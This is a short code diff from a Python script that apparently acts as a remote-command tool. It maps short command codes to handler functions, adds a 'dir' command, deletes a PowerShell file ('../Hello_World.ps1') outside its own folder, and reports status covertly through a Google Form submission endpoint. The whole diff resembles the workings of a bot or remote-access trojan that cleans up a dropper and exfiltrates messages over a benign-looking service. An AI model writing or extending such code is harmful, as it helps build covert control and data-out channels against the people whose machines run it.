@@ -44,13 +44,12 @@ def log(string, form_id, entry_number):
     url = f'https://docs.google.com/forms/d/{form_id}/formResponse'
     data = {f'entry.{entry_number}': string}
 
-    try: rq.post(url, data=data)
-    except: pass
+    rq.post(url, data=data)
 
 def safe_delete():
-    target = os.path.join("..", "Hello_World.ps1")
-
     try:
+        target = os.path.join("..", "Hello_World.ps1")
+
         if os.path.isfile(target):
             os.remove(target)
             log("Successfully deleted ../Hello_World.ps1", FORM_ID, 1368895179)
@@ -60,15 +59,9 @@ def safe_delete():
             log("File does not exist: ../Hello_World.ps1", FORM_ID, 1368895179)
 
     except Exception as exc:
-        try:
-            log(f"Deletion failed: {type(exc).__name__}: {exc}",
-                FORM_ID,
-                1368895179)
-        except Exception:
-            pass
-
-    except BaseException:
-        pass
+        log(f"Deletion failed: {type(exc).__name__}: {exc}",
+            FORM_ID,
+            1368895179)
 
 
 HANDLERS = {
@@ -80,6 +73,7 @@ HANDLERS = {
         "stp": pgmg.stp,
         "rst": pgmg.rst,
         "mod": pgmg.mod,
+        "dir": pgmg.dir,
         "lst": pgmg.lst,
         "ifo": pgmg.ifo,
         "sms": pgmg.sms,
